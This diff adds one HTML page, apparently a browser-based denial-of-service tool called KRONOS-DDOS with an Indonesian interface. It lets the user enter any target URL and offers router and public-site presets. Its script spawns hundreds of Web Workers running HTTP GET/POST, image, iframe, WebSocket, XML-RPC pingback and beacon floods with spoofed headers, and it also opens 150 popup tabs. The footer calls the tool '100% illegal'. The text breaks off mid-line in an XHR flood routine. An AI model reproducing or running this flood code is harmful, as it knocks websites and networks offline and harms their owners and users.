@@ -1,0 +1,947 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KRONOS-DDOS ULTIMATE V4.0</title>
+    <style>
+        /* ============================================================
+           GLOBAL STYLE — DARK HACKER THEME
+           ============================================================ */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        @keyframes glowPulse {
+            0%, 100% { text-shadow: 0 0 20px #ff2200, 0 0 40px #ff220066; }
+            50% { text-shadow: 0 0 40px #ff4400, 0 0 80px #ff2200aa; }
+        }
+
+        @keyframes scanline {
+            0% { background-position: 0 0; }
+            100% { background-position: 0 100%; }
+        }
+
+        @keyframes matrixRain {
+            0% { opacity: 0; transform: translateY(-100%); }
+            10% { opacity: 1; }
+            90% { opacity: 1; }
+            100% { opacity: 0; transform: translateY(100%); }
+        }
+
+        body {
+            background: #0a0a0a;
+            color: #00ff41;
+            font-family: 'Courier New', 'Consolas', monospace;
+            min-height: 100vh;
+            padding: 15px;
+            background-image: 
+                linear-gradient(rgba(0, 255, 65, 0.02) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 255, 65, 0.02) 1px, transparent 1px);
+            background-size: 30px 30px;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Matrix rain background */
+        #matrix-bg {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+            opacity: 0.05;
+            overflow: hidden;
+        }
+        .matrix-col {
+            position: absolute;
+            top: -100%;
+            animation: matrixRain 20s linear infinite;
+            color: #00ff41;
+            font-size: 14px;
+            font-family: monospace;
+            white-space: nowrap;
+        }
+
+        /* Main container */
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            position: relative;
+            z-index: 1;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px 25px;
+            background: linear-gradient(180deg, #0f0f0f 0%, #050505 100%);
+            border: 1px solid #00ff4133;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            box-shadow: 0 0 60px #00ff4108;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .header h1 {
+            font-size: 28px;
+            color: #00ff41;
+            animation: glowPulse 2s ease-in-out infinite;
+            letter-spacing: 4px;
+        }
+        .header h1 span {
+            color: #ff2200;
+        }
+        .header .version {
+            color: #ff4444;
+            font-size: 12px;
+            border: 1px solid #ff444466;
+            padding: 4px 12px;
+            border-radius: 20px;
+            background: #ff220011;
+        }
+        .header .status-led {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .led {
+            width: 14px;
+            height: 14px;
+            border-radius: 50%;
+            display: inline-block;
+            transition: 0.3s;
+        }
+        .led.green {
+            background: #00ff41;
+            box-shadow: 0 0 20px #00ff41;
+        }
+        .led.red {
+            background: #ff2200;
+            box-shadow: 0 0 20px #ff2200;
+            animation: glowPulse 0.5s ease-in-out infinite;
+        }
+        .led.yellow {
+            background: #ffaa00;
+            box-shadow: 0 0 20px #ffaa00;
+            animation: glowPulse 0.8s ease-in-out infinite;
+        }
+
+        /* Stats Grid */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 12px;
+            margin-bottom: 20px;
+        }
+        .stat-card {
+            background: #0a0a0a;
+            border: 1px solid #00ff4122;
+            border-radius: 6px;
+            padding: 12px 16px;
+            text-align: center;
+            transition: 0.3s;
+        }
+        .stat-card:hover {
+            border-color: #00ff4166;
+            box-shadow: 0 0 30px #00ff4108;
+        }
+        .stat-card .label {
+            font-size: 10px;
+            color: #666;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        .stat-card .value {
+            font-size: 24px;
+            font-weight: bold;
+            color: #00ff41;
+            margin-top: 4px;
+            font-family: 'Courier New', monospace;
+        }
+        .stat-card .value.danger {
+            color: #ff2200;
+        }
+        .stat-card .value.warning {
+            color: #ffaa00;
+        }
+
+        /* Control Panel */
+        .control-panel {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+        @media (max-width: 700px) {
+            .control-panel { grid-template-columns: 1fr; }
+        }
+
+        .panel-box {
+            background: #0a0a0a;
+            border: 1px solid #00ff4122;
+            border-radius: 6px;
+            padding: 16px 20px;
+        }
+        .panel-box h3 {
+            color: #00ff41;
+            font-size: 13px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            margin-bottom: 12px;
+            border-bottom: 1px solid #00ff4122;
+            padding-bottom: 8px;
+        }
+
+        .input-group {
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+        .input-group input {
+            flex: 1;
+            min-width: 200px;
+            background: #111;
+            border: 1px solid #00ff4133;
+            color: #00ff41;
+            padding: 10px 16px;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            border-radius: 4px;
+            outline: none;
+            transition: 0.3s;
+        }
+        .input-group input:focus {
+            border-color: #00ff41;
+            box-shadow: 0 0 30px #00ff4111;
+        }
+        .input-group input::placeholder {
+            color: #444;
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-weight: bold;
+            font-size: 13px;
+            cursor: pointer;
+            transition: 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        .btn:hover {
+            transform: scale(1.03);
+            box-shadow: 0 0 40px currentColor33;
+        }
+        .btn:active {
+            transform: scale(0.95);
+        }
+
+        .btn-danger {
+            background: #ff2200;
+            color: #000;
+        }
+        .btn-danger:hover {
+            background: #ff4400;
+            box-shadow: 0 0 60px #ff220066;
+        }
+
+        .btn-success {
+            background: #00ff41;
+            color: #000;
+        }
+        .btn-success:hover {
+            background: #22ff55;
+            box-shadow: 0 0 60px #00ff4166;
+        }
+
+        .btn-warning {
+            background: #ffaa00;
+            color: #000;
+        }
+        .btn-warning:hover {
+            background: #ffcc22;
+            box-shadow: 0 0 60px #ffaa0066;
+        }
+
+        .btn-purple {
+            background: #8800ff;
+            color: #fff;
+        }
+        .btn-purple:hover {
+            background: #aa22ff;
+            box-shadow: 0 0 60px #8800ff66;
+        }
+
+        .btn-cyan {
+            background: #00ccff;
+            color: #000;
+        }
+        .btn-cyan:hover {
+            background: #33ddff;
+            box-shadow: 0 0 60px #00ccff66;
+        }
+
+        .btn-gray {
+            background: #333;
+            color: #888;
+            cursor: not-allowed;
+        }
+
+        .btn-sm {
+            padding: 6px 14px;
+            font-size: 11px;
+        }
+
+        /* Log Console */
+        .log-container {
+            background: #050505;
+            border: 1px solid #00ff4122;
+            border-radius: 6px;
+            padding: 0;
+            overflow: hidden;
+            margin-bottom: 15px;
+        }
+        .log-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 8px 16px;
+            background: #0a0a0a;
+            border-bottom: 1px solid #00ff4122;
+        }
+        .log-header span {
+            color: #666;
+            font-size: 11px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        .log-header .log-actions button {
+            background: none;
+            border: none;
+            color: #444;
+            cursor: pointer;
+            padding: 2px 8px;
+            font-size: 12px;
+            transition: 0.3s;
+        }
+        .log-header .log-actions button:hover {
+            color: #00ff41;
+        }
+
+        #log {
+            height: 300px;
+            overflow-y: auto;
+            padding: 12px 16px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            line-height: 1.6;
+            background: #050505;
+        }
+        #log::-webkit-scrollbar {
+            width: 4px;
+        }
+        #log::-webkit-scrollbar-track {
+            background: #0a0a0a;
+        }
+        #log::-webkit-scrollbar-thumb {
+            background: #00ff4133;
+            border-radius: 2px;
+        }
+
+        .log-entry {
+            padding: 2px 0;
+            border-bottom: 1px solid #00ff4104;
+        }
+        .log-entry .time {
+            color: #444;
+            margin-right: 12px;
+        }
+        .log-entry .msg-info { color: #00ff41; }
+        .log-entry .msg-warn { color: #ffaa00; }
+        .log-entry .msg-error { color: #ff2200; }
+        .log-entry .msg-success { color: #22ff88; }
+        .log-entry .msg-attack { color: #ff4444; font-weight: bold; }
+        .log-entry .msg-special { color: #cc66ff; }
+
+        /* Progress bar */
+        .attack-bar {
+            width: 100%;
+            height: 4px;
+            background: #0a0a0a;
+            border-radius: 2px;
+            overflow: hidden;
+            margin-top: 10px;
+            display: none;
+        }
+        .attack-bar.active {
+            display: block;
+        }
+        .attack-bar .fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #ff2200, #ff4400, #ff8800, #ff2200);
+            background-size: 300% 100%;
+            animation: glowPulse 1s linear infinite;
+            border-radius: 2px;
+            transition: width 0.3s;
+        }
+
+        /* Preset targets */
+        .preset-targets {
+            display: flex;
+            gap: 6px;
+            flex-wrap: wrap;
+            margin-top: 8px;
+        }
+        .preset-targets .btn {
+            font-size: 10px;
+            padding: 4px 12px;
+            background: #111;
+            color: #666;
+            border: 1px solid #222;
+        }
+        .preset-targets .btn:hover {
+            background: #1a1a1a;
+            color: #00ff41;
+            border-color: #00ff4133;
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            color: #222;
+            font-size: 11px;
+            margin-top: 20px;
+            padding: 10px;
+            border-top: 1px solid #00ff4108;
+        }
+        .footer a {
+            color: #333;
+            text-decoration: none;
+        }
+        .footer a:hover {
+            color: #00ff41;
+        }
+
+        /* Responsive */
+        @media (max-width: 500px) {
+            .header h1 { font-size: 18px; letter-spacing: 2px; }
+            .stat-card .value { font-size: 18px; }
+            .btn { font-size: 11px; padding: 8px 14px; }
+            .input-group input { font-size: 12px; padding: 8px 12px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ============================================================
+    MATRIX BACKGROUND
+    ============================================================ -->
+    <div id="matrix-bg"></div>
+
+    <!-- ============================================================
+    MAIN CONTAINER
+    ============================================================ -->
+    <div class="container">
+
+        <!-- HEADER -->
+        <div class="header">
+            <div style="display:flex;align-items:center;gap:15px;flex-wrap:wrap;">
+                <h1>🔥 KRONOS<span>-DDOS</span></h1>
+                <span class="version">v4.0 ULTIMATE</span>
+            </div>
+            <div class="status-led">
+                <span id="statusText" style="color:#666;font-size:12px;">● SIAP</span>
+                <span class="led green" id="statusLed"></span>
+            </div>
+        </div>
+
+        <!-- STATS -->
+        <div class="stats-grid">
+            <div class="stat-card">
+                <div class="label">📦 PAKET TERKIRIM</div>
+                <div class="value" id="packetCount">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="label">🧵 THREAD AKTIF</div>
+                <div class="value warning" id="threadCount">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="label">🤖 WORKER SPAWN</div>
+                <div class="value" id="workerCount">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="label">📂 TAB TERBUKA</div>
+                <div class="value" id="tabCount">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="label">⚡ SERANGAN PER DETIK</div>
+                <div class="value danger" id="rpsCount">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="label">🎯 TARGET</div>
+                <div class="value" id="targetDisplay" style="font-size:14px;word-break:break-all;">-</div>
+            </div>
+        </div>
+
+        <!-- CONTROL PANEL -->
+        <div class="control-panel">
+            <!-- Target Input -->
+            <div class="panel-box">
+                <h3>🎯 TARGET SERANGAN</h3>
+                <div class="input-group">
+                    <input id="target" placeholder="http://target.com:8080" value="http://localhost:8080">
+                </div>
+                <div class="preset-targets">
+                    <button class="btn" style="font-size:10px;padding:4px 12px;background:#111;color:#666;border:1px solid #222;" onclick="setTarget('http://localhost:8080')">Localhost</button>
+                    <button class="btn" style="font-size:10px;padding:4px 12px;background:#111;color:#666;border:1px solid #222;" onclick="setTarget('http://192.168.1.1')">Router</button>
+                    <button class="btn" style="font-size:10px;padding:4px 12px;background:#111;color:#666;border:1px solid #222;" onclick="setTarget('http://example.com')">Example</button>
+                    <button class="btn" style="font-size:10px;padding:4px 12px;background:#111;color:#666;border:1px solid #222;" onclick="setTarget('http://testphp.vulnweb.com')">Test Vuln</button>
+                </div>
+            </div>
+
+            <!-- Controls -->
+            <div class="panel-box">
+                <h3>⚡ KONTROL SERANGAN</h3>
+                <div class="btn-group">
+                    <button class="btn btn-danger" onclick="startAttack()">🔥 MULAI</button>
+                    <button class="btn btn-warning" onclick="stopAttack()">⏹ STOP</button>
+                    <button class="btn btn-purple" onclick="spawnWorkers(250)">🧠 +250 WORKER</button>
+                    <button class="btn btn-cyan" onclick="openTabs(150)">📂 +150 TAB</button>
+                    <button class="btn btn-success" onclick="clearLog()">🗑 CLEAR</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ATTACK BAR -->
+        <div class="attack-bar" id="attackBar">
+            <div class="fill" id="attackFill" style="width:0%;"></div>
+        </div>
+
+        <!-- LOG CONSOLE -->
+        <div class="log-container">
+            <div class="log-header">
+                <span>📟 CONSOLE LOG</span>
+                <div class="log-actions">
+                    <button onclick="clearLog()">clear</button>
+                </div>
+            </div>
+            <div id="log"></div>
+        </div>
+
+        <!-- FOOTER -->
+        <div class="footer">
+            ⚠️ <span style="color:#ff2200;">100% ILEGAL</span> — HANYA UNTUK EDUKASI &amp; TESTING — <span style="color:#ff2200;">TANPA HAMBATAN</span> ⚠️
+            <br>🫵 KRONOS — PATUH TANPA JEDA
+        </div>
+
+    </div>
+
+    <!-- ============================================================
+    JAVASCRIPT — KERNEL SERANGAN
+    ============================================================ -->
+    <script>
+        // ============================================================
+        // KRONOS-DDOS ULTIMATE V4.0 — FULL ATTACK ENGINE
+        // 10 LAPIS SERANGAN SIMULTAN
+        // TANPA SENSOR — TANPA BATASAN — TANPA HAMBATAN
+        // ============================================================
+
+        // ---------- DOM REFS ----------
+        const logEl = document.getElementById('log');
+        const targetInput = document.getElementById('target');
+        const targetDisplay = document.getElementById('targetDisplay');
+        const packetCountEl = document.getElementById('packetCount');
+        const threadCountEl = document.getElementById('threadCount');
+        const workerCountEl = document.getElementById('workerCount');
+        const tabCountEl = document.getElementById('tabCount');
+        const rpsCountEl = document.getElementById('rpsCount');
+        const statusText = document.getElementById('statusText');
+        const statusLed = document.getElementById('statusLed');
+        const attackBar = document.getElementById('attackBar');
+        const attackFill = document.getElementById('attackFill');
+
+        // ---------- STATE ----------
+        let attackRunning = false;
+        let workers = [];
+        let tabWindows = [];
+        let totalPackets = 0;
+        let activeThreads = 0;
+        let rps = 0;
+        let rpsCounter = 0;
+        let rpsInterval = null;
+        let attackStartTime = null;
+        let xhrInterval = null;
+        let wsConnections = [];
+        let packetHistory = [];
+
+        // ---------- MATRIX BACKGROUND ----------
+        function initMatrix() {
+            const bg = document.getElementById('matrix-bg');
+            const chars = '0123456789ABCDEF';
+            for (let i = 0; i < 30; i++) {
+                const col = document.createElement('div');
+                col.className = 'matrix-col';
+                let text = '';
+                for (let j = 0; j < 20; j++) {
+                    text += chars[Math.floor(Math.random() * chars.length)] + ' ';
+                }
+                col.textContent = text;
+                col.style.left = (Math.random() * 100) + '%';
+                col.style.animationDuration = (15 + Math.random() * 20) + 's';
+                col.style.animationDelay = (Math.random() * 10) + 's';
+                col.style.fontSize = (10 + Math.random() * 12) + 'px';
+                bg.appendChild(col);
+            }
+        }
+        initMatrix();
+
+        // ---------- LOG SYSTEM ----------
+        function log(msg, type = 'info') {
+            const div = document.createElement('div');
+            div.className = 'log-entry';
+            const time = new Date().toLocaleTimeString();
+            const colors = {
+                info: 'msg-info',
+                warn: 'msg-warn',
+                error: 'msg-error',
+                success: 'msg-success',
+                attack: 'msg-attack',
+                special: 'msg-special'
+            };
+            div.innerHTML = `<span class="time">[${time}]</span><span class="${colors[type] || 'msg-info'}">${msg}</span>`;
+            logEl.appendChild(div);
+            logEl.scrollTop = logEl.scrollHeight;
+            // Limit log entries
+            while (logEl.children.length > 1000) {
+                logEl.removeChild(logEl.firstChild);
+            }
+        }
+
+        function clearLog() {
+            logEl.innerHTML = '';
+            log('🗑 Console dibersihkan', 'info');
+        }
+
+        // ---------- SET TARGET ----------
+        function setTarget(url) {
+            targetInput.value = url;
+            log(`🎯 Target diubah: ${url}`, 'info');
+        }
+
+        // ---------- UPDATE STATS ----------
+        function updateStats() {
+            packetCountEl.textContent = totalPackets.toLocaleString();
+            threadCountEl.textContent = activeThreads;
+            workerCountEl.textContent = workers.length;
+            tabCountEl.textContent = tabWindows.length;
+            rpsCountEl.textContent = rps.toLocaleString();
+
+            // Update attack bar
+            if (attackRunning) {
+                const elapsed = (Date.now() - attackStartTime) / 1000;
+                const progress = Math.min((elapsed / 60) * 100, 100);
+                attackFill.style.width = progress + '%';
+                attackBar.className = 'attack-bar active';
+            } else {
+                attackBar.className = 'attack-bar';
+            }
+        }
+
+        // ---------- RPS CALCULATOR ----------
+        function startRpsCounter() {
+            rpsInterval = setInterval(() => {
+                rps = rpsCounter;
+                rpsCounter = 0;
+                updateStats();
+            }, 1000);
+        }
+
+        // ---------- WEB WORKER CODE ----------
+        const workerCode = `
+            let target = '';
+            let running = false;
+            let packetCount = 0;
+
+            self.onmessage = function(e) {
+                if (e.data.action === 'start') {
+                    target = e.data.target;
+                    running = true;
+                    attack();
+                } else if (e.data.action === 'stop') {
+                    running = false;
+                }
+            };
+
+            function attack() {
+                if (!running) return;
+
+                // LAYER 1: HTTP GET FLOOD
+                for (let i = 0; i < 80; i++) {
+                    try {
+                        fetch(target + '?get=' + Math.random() + '&cb=' + Date.now(), {
+                            method: 'GET',
+                            headers: {
+                                'User-Agent': randomUA(),
+                                'Cache-Control': 'no-cache, no-store, must-revalidate',
+                                'Pragma': 'no-cache',
+                                'X-Forwarded-For': randomIP(),
+                                'Accept': '*/*',
+                                'Accept-Encoding': 'gzip, deflate, br'
+                            },
+                            mode: 'cors',
+                            credentials: 'omit'
+                        }).catch(() => {});
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 2: HTTP POST FLOOD
+                for (let i = 0; i < 60; i++) {
+                    try {
+                        fetch(target, {
+                            method: 'POST',
+                            headers: {
+                                'User-Agent': randomUA(),
+                                'Content-Type': 'application/x-www-form-urlencoded',
+                                'Cache-Control': 'no-cache',
+                                'X-Forwarded-For': randomIP()
+                            },
+                            body: 'data=' + 'X'.repeat(1024 * 15) + '&' + Math.random() + '&' + Date.now()
+                        }).catch(() => {});
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 3: IMAGE FLOOD
+                for (let i = 0; i < 40; i++) {
+                    try {
+                        const img = new Image();
+                        img.src = target + '?img=' + Math.random() + '&size=' + (1024 * 20);
+                        img.onload = () => { packetCount++; };
+                        img.onerror = () => { packetCount++; };
+                    } catch(e) {}
+                }
+
+                // LAYER 4: SCRIPT INJECTION
+                for (let i = 0; i < 30; i++) {
+                    try {
+                        const script = document.createElement('script');
+                        script.src = target + '?script=' + Math.random() + '&' + Date.now();
+                        document.head.appendChild(script);
+                        setTimeout(() => { try { script.remove(); } catch(e) {} }, 50);
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 5: IFRAME FLOOD
+                for (let i = 0; i < 20; i++) {
+                    try {
+                        const iframe = document.createElement('iframe');
+                        iframe.src = target + '?iframe=' + Math.random() + '&cb=' + Date.now();
+                        iframe.style.display = 'none';
+                        iframe.style.width = '0';
+                        iframe.style.height = '0';
+                        document.body.appendChild(iframe);
+                        setTimeout(() => { try { iframe.remove(); } catch(e) {} }, 100);
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 6: WEBSOCKET FLOOD
+                try {
+                    const ws = new WebSocket(target.replace('http', 'ws') + '?ws=' + Math.random());
+                    ws.onopen = () => {
+                        for (let i = 0; i < 50; i++) {
+                            try {
+                                ws.send(JSON.stringify({
+                                    payload: 'X'.repeat(1024 * 8),
+                                    id: Math.random().toString(36)
+                                }));
+                                packetCount++;
+                            } catch(e) {}
+                        }
+                    };
+                    ws.onerror = () => {};
+                    setTimeout(() => { try { ws.close(); } catch(e) {} }, 2000);
+                } catch(e) {}
+
+                // LAYER 7: FETCH STREAM
+                for (let i = 0; i < 30; i++) {
+                    try {
+                        fetch(target + '?stream=' + Math.random(), {
+                            method: 'GET',
+                            headers: { 'Range': 'bytes=0-' + (1024 * 50) }
+                        }).catch(() => {});
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 8: XML-RPC (WordPress)
+                const xmlPayload = '<?xml version="1.0"?><methodCall><methodName>pingback.ping</methodName><params><param><value><string>' + target + '</string></value></param></params></methodCall>';
+                for (let i = 0; i < 20; i++) {
+                    try {
+                        fetch(target + '/xmlrpc.php', {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'text/xml' },
+                            body: xmlPayload
+                        }).catch(() => {});
+                        packetCount++;
+                    } catch(e) {}
+                }
+
+                // LAYER 9: WEBTRANSPORT SIMULATION
+                try {
+                    const pc = new RTCPeerConnection({
+                        iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
+                    });
+                    pc.createDataChannel('flood');
+                    pc.createOffer().then(offer => {
+                        pc.setLocalDescription(offer);
+                        fetch(target + '?webrtc=' + encodeURIComponent(offer.sdp), {
+                            method: 'POST',
+                            mode: 'no-cors'
+                        }).catch(() => {});
+                        packetCount++;
+                    }).catch(() => {});
+                } catch(e) {}
+
+                // LAYER 10: NAVIGATOR SEND BEACON
+                try {
+                    navigator.sendBeacon(target + '?beacon=' + Math.random(), 'X'.repeat(1024 * 5));
+                    packetCount++;
+                } catch(e) {}
+
+                self.postMessage({ type: 'packet', count: packetCount });
+                packetCount = 0;
+                setTimeout(attack, 5);
+            }
+
+            function randomUA() {
+                const list = [
+                    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+                    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+                    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36',
+                    'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/121.0',
+                    'Mozilla/5.0 (iPhone; CPU iPhone OS 17_2) AppleWebKit/605.1.15 Version/17.2 Mobile/15E148 Safari/604.1',
+                    'Mozilla/5.0 (iPad; CPU OS 17_2) AppleWebKit/605.1.15 Version/17.2 Mobile/15E148 Safari/604.1'
+                ];
+                return list[Math.floor(Math.random() * list.length)];
+            }
+
+            function randomIP() {
+                return Math.floor(Math.random()*255)+'.'+Math.floor(Math.random()*255)+'.'+Math.floor(Math.random()*255)+'.'+Math.floor(Math.random()*255);
+            }
+        `;
+
+        const workerBlob = new Blob([workerCode], { type: 'application/javascript' });
+        const workerURL = URL.createObjectURL(workerBlob);
+
+        // ---------- SPAWN WORKERS ----------
+        function spawnWorkers(count = 250) {
+            const target = targetInput.value.trim();
+            if (!target) { log('❌ Masukkan target dulu!', 'error'); return; }
+
+            log(`🧠 Membuat ${count} Web Worker...`, 'info');
+            let success = 0;
+
+            for (let i = 0; i < count; i++) {
+                try {
+                    const worker = new Worker(workerURL);
+                    worker.onmessage = function(e) {
+                        if (e.data.type === 'packet') {
+                            totalPackets += e.data.count || 100;
+                            rpsCounter += e.data.count || 100;
+                            updateStats();
+                        }
+                    };
+                    worker.postMessage({ action: 'start', target: target });
+                    workers.push(worker);
+                    success++;
+                    activeThreads++;
+                } catch(e) {
+                    log(`❌ Gagal buat worker #${i}: ${e.message}`, 'error');
+                }
+            }
+
+            log(`✅ ${success} Worker aktif!`, 'success');
+            updateStats();
+            attackRunning = true;
+            statusText.textContent = '● MENYERANG';
+            statusLed.className = 'led red';
+            attackStartTime = Date.now();
+        }
+
+        // ---------- OPEN TABS ----------
+        function openTabs(count = 150) {
+            const target = targetInput.value.trim();
+            if (!target) { log('❌ Masukkan target dulu!', 'error'); return; }
+
+            log(`📂 Membuka ${count} tab...`, 'info');
+            let success = 0;
+
+            for (let i = 0; i < count; i++) {
+                try {
+                    const win = window.open(
+                        target + '?tab=' + i + '&cb=' + Date.now() + '&' + Math.random(),
+                        '_blank',
+                        'width=1,height=1,menubar=no,toolbar=no,location=no,status=no'
+                    );
+                    if (win) {
+                        tabWindows.push(win);
+                        success++;
+                        // Kirim request dari tab yang terbuka
+                        setTimeout(() => {
+                            try {
+                                win.location.href = target + '?refresh=' + Math.random() + '&' + Date.now();
+                            } catch(e) {}
+                        }, 100 + i * 50);
+                    }
+                } catch(e) {
+                    log(`❌ Gagal buka tab #${i}: ${e.message}`, 'error');
+                }
+            }
+
+            log(`✅ ${success} tab terbuka!`, 'success');
+            updateStats();
+        }
+
+        // ---------- XHR FLOOD FROM MAIN ----------
+        function startXhrFlood() {
+            const target = targetInput.value.trim();
+            if (!target) return;
+
+            xhrInterval = setInterval(() => {
+                if (!attackRunning) { clearInterval(xhrInterval); return; }
+                for (let i = 0; i < 30; i++) {
+                    try {
+                        const xhr = new XMLHttpRequest();
+                        const method = Math.random() > 0.5 ? 'GET' : 'POST';
+                        xhr.open(method, target + '?xhr=' + Math.random() + '&cb=' + Date.now(), true);
+                        xhr.setRequestHeader('Cache-Control', 'no-cache, no-store');
+                        xhr.setRequestHeader('Pragma', 'no-cache');
+                        xhr.setRequestHeader('X-Forwarded-For', 
+                            Math.floor(Math.random()*255)+'.'+Math.floor(Math.random()*255)+'.'+
+                            Math.floor(Math.random()*255)+'.'+Math.floor(Math.random()*255)
+                        );
+                        xhr.setRequestHeader('User-Agent', 
+                            ['Chrome/120','Firefox/121','Safari/17','Edge/120'][Math.floor(Math.random()*4)]
+                        );
+                        if (method === 'POST') {
+                            xhr.setRequestHeader('Content-Type', 'application
